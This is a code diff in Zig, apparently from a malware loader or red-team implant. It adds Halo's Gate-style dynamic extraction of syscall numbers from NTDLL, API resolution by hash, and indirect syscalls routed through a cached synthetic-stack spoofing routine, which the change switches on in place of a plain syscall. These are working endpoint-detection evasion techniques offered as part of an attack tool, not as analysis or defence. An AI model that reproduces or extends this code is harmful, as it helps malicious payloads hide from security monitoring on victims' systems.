@@ -26,6 +26,9 @@ pub inline fn read_ssn(func: ?[*]const u8) ?u16 {
     return null;
 }
 
+//@critical
+//@stage: 3
+//@note: Dynamically extract SSN from NTDLL
 pub inline fn HalosGate(func_addr: [*]const u8) ?u16 {
     // If we can read it directly, great.
     return read_ssn(func_addr);
@@ -75,6 +78,11 @@ const stack_spoof = @import("../evasion/stack_spoof.zig");
 extern fn DoSyscall(ssn: u16, gadget: usize, arg_count: usize, args_ptr: [*]const usize) usize;
 extern fn SpoofCall(ssn: usize, target: usize, gadget: usize, arg_count: usize, args_ptr: [*]const usize, spoof_data: *stack_spoof.SpoofData) usize;
 
+var cached_spoof_template: ?stack_spoof.SpoofData = null;
+
+//@critical
+//@stage: 3
+//@note: Indirect syscall execution with Deep Stack Spoofing support
 pub inline fn callSyscall(comptime dll_hash: u32, comptime func_hash: u32, args: anytype) usize {
     const addr = resolver.resolveAPI(dll_hash, func_hash) orelse {
         dbg("Failed to resolve API hash: 0x{X}", .{func_hash});
@@ -92,8 +100,6 @@ pub inline fn callSyscall(comptime dll_hash: u32, comptime func_hash: u32, args:
             return 0xC0000003;
         };
     }
-
-    // dbg("Syscall: Hash=0x{X}, SSN={d}, Gadget=0x{X}, Addr=0x{X}", .{ func_hash, ssn, gadget_addr, @intFromPtr(addr) });
 
     const ArgType = @TypeOf(args);
     const arg_count = std.meta.fields(ArgType).len;
@@ -113,18 +119,24 @@ pub inline fn callSyscall(comptime dll_hash: u32, comptime func_hash: u32, args:
         }
     }
 
-    // Advanced: Use Stack Spoofing (TEMPORARILY DISABLED FOR VERIFICATION)
-    // var spoof_data = std.mem.zeroes(stack_spoof.SpoofData);
-    // stack_spoof.setupSyntheticStack(&spoof_data) catch {
-    //     // Fallback to direct indirect syscall if spoof setup fails
-    //     return DoSyscall(ssn, gadget_addr, arg_count, &syscall_args);
-    // };
+    // Optimization: Initialize spoof template once to avoid heavy module scanning
+    if (cached_spoof_template == null) {
+        var template = std.mem.zeroes(stack_spoof.SpoofData);
+        stack_spoof.setupSyntheticStack(&template) catch {
+            // Fallback if setup fails
+            return DoSyscall(ssn, gadget_addr, arg_count, &syscall_args);
+        };
+        cached_spoof_template = template;
+    }
 
-    // spoof_data.ssn = ssn;
-    // // We pass 0 as target to indicate a syscall (it will use data.ssn and gadget_addr)
-    // return SpoofCall(ssn, 0, gadget_addr, arg_count, &syscall_args, &spoof_data);
-
-    return DoSyscall(ssn, gadget_addr, arg_count, &syscall_args);
+    var spoof_data = cached_spoof_template.?;
+    
+    // Fill in the dynamic parts for this specific call
+    spoof_data.ssn = ssn;
+    spoof_data.target_api = 0; // 0 indicates a syscall
+    spoof_data.syscall_gadget = gadget_addr;
+    
+    return SpoofCall(@as(usize, ssn), 0, gadget_addr, arg_count, &syscall_args, &spoof_data);
 }
 
 pub fn NtQuerySystemInformation(system_info_class: u32, system_info: ?*anyopaque, system_info_len: u32, return_len: ?*u32) usize {
